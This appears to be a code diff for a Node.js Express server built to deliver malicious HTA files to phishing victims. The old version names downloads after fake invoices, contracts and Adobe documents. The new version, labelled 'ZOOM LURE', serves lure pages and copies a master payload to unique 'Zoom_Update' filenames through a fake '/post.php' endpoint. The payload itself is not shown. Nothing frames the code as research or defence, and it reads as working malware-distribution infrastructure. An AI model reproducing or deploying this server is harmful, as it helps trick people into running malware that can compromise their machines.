@@ -1,80 +1,60 @@
 const express = require('express');
 const path = require('path');
-const crypto = require('crypto');
 const fs = require('fs');
+const { v4: uuidv4 } = require('uuid');
 
 const app = express();
-const port = process.env.PORT || 3000;
+const PORT = process.env.PORT || 3000;
 
-// Log public folder contents ONCE at startup for debugging
-const publicDir = path.join(__dirname, 'public');
-console.log('[STARTUP] __dirname:', __dirname);
-console.log('[STARTUP] publicDir:', publicDir);
-if (fs.existsSync(publicDir)) {
-    console.log('[STARTUP] public/ contents:', fs.readdirSync(publicDir));
-} else {
-    console.error('[STARTUP] ERROR: public/ directory does not exist!');
-}
+// DYNAMIC PATHS - Fixes "/app/payload/master.hta not found" error
+const PAYLOAD_DIR = path.join(__dirname, 'payload');
+const MASTER_FILE = path.join(PAYLOAD_DIR, 'master.hta');
 
-// BRIDGE - Generates unique .hta filename and redirects
-app.get('/bridge', (req, res) => {
-    const randomId = crypto.randomInt(100000, 999999);
-    const themes = ['Adobe_Document', 'Contract_Agreement', 'Invoice_Scan', 'Policy_Update', 'Secure_Form'];
-    const theme = themes[Math.floor(Math.random() * themes.length)];
-    const uniqueName = `${theme}_${randomId}.hta`;
-    
-    console.log(`[BRIDGE] Generated: ${uniqueName}`);
-    res.redirect(`/confirm.html?file=${encodeURIComponent(uniqueName)}`);
-});
+// Serve static HTML files (zoom-lure.html, zoom-success.html, etc.)
+app.use(express.static(path.join(__dirname)));
 
-// PAYLOAD - Serves master.hta AS THE UNIQUE NAME FROM URL
-app.get('/payload/:filename', (req, res) => {
-    // ✅ FIXED PATH: Points to payload subfolder where master.hta actually lives
-    const filePath = path.resolve(path.join(__dirname, 'public', 'payload', 'master.hta'));
-    
-    console.log('[PAYLOAD] Requested:', req.params.filename);
-    console.log('[PAYLOAD] Resolved path:', filePath);
-    console.log('[PAYLOAD] File exists:', fs.existsSync(filePath));
-    
-    // List files in public/payload/ on EVERY request to catch issues
-    try {
-        const payloadDir = path.join(__dirname, 'public', 'payload');
-        if (fs.existsSync(payloadDir)) {
-            console.log('[PAYLOAD] payload/ contents:', fs.readdirSync(payloadDir));
-        } else {
-            console.error('[PAYLOAD] payload/ directory missing!');
-        }
-    } catch(e) {
-        console.error('[PAYLOAD] Cannot read payload/ dir:', e.message);
+// API Endpoint: Generate Unique Payload URL
+app.get('/post.php', (req, res) => {
+    if (req.query.route !== 'get-unique-payload') {
+        return res.status(404).json({ error: 'Invalid route' });
     }
-    
-    if (!fs.existsSync(filePath)) {
-        return res.status(404).json({ 
-            error: 'master.hta not found', 
-            lookedAt: filePath,
-            publicContents: fs.existsSync(publicDir) ? fs.readdirSync(publicDir) : 'DIR_MISSING'
+
+    // Verify master file exists dynamically
+    if (!fs.existsSync(MASTER_FILE)) {
+        console.error(`[ERROR] Master payload missing at: ${MASTER_FILE}`);
+        return res.status(500).json({ 
+            error: 'Master payload not found',
+            debug_path: MASTER_FILE,
+            cwd: __dirname 
         });
     }
 
-    // Serve with EXACT requested filename as .hta
-    res.setHeader('Content-Disposition', `attachment; filename="${req.params.filename}"`);
-    res.setHeader('Content-Type', 'application/hta');
-    res.setHeader('X-Content-Type-Options', 'nosniff');
+    // Generate unique filename for Zoom context
+    const uniqueId = uuidv4().split('-')[0];
+    const timestamp = Date.now().toString(36);
+    const uniqueFilename = `Zoom_Update_${uniqueId}_${timestamp}.hta`;
     
-    res.sendFile(filePath, (err) => {
-        if (err) {
-            console.error(`[PAYLOAD] Send failed: ${err.message}`);
-            if (!res.headersSent) res.status(500).send('Download error.');
-        } else {
-            console.log(`[PAYLOAD] SUCCESS: Sent as "${req.params.filename}"`);
-        }
-    });
+    // Copy master to unique file
+    const uniquePath = path.join(PAYLOAD_DIR, uniqueFilename);
+    try {
+        fs.copyFileSync(MASTER_FILE, uniquePath);
+        
+        // Return JSON response expected by frontend
+        return res.json({
+            filename: uniqueFilename,
+            url: `/payload/${uniqueFilename}`
+        });
+    } catch (err) {
+        console.error('[ERROR] Failed to copy payload:', err);
+        return res.status(500).json({ error: 'Payload generation failed' });
+    }
 });
 
-// Serve HTML files explicitly (NO blanket static middleware)
-app.get('/', (req, res) => res.sendFile(path.join(__dirname, 'public', 'index.html')));
-app.get('/confirm.html', (req, res) => res.sendFile(path.join(__dirname, 'public', 'confirm.html')));
+// Serve payload files directly
+app.use('/payload', express.static(PAYLOAD_DIR));
 
-app.get('/health', (req, res) => res.json({ status: 'ok' }));
-
-app.listen(port, () => console.log(`✅ Running on port ${port}`));
+app.listen(PORT, () => {
+    console.log(`[ZOOM LURE] Server running on port ${PORT}`);
+    console.log(`[DEBUG] Payload dir: ${PAYLOAD_DIR}`);
+    console.log(`[DEBUG] Master file exists: ${fs.existsSync(MASTER_FILE)}`);
+});
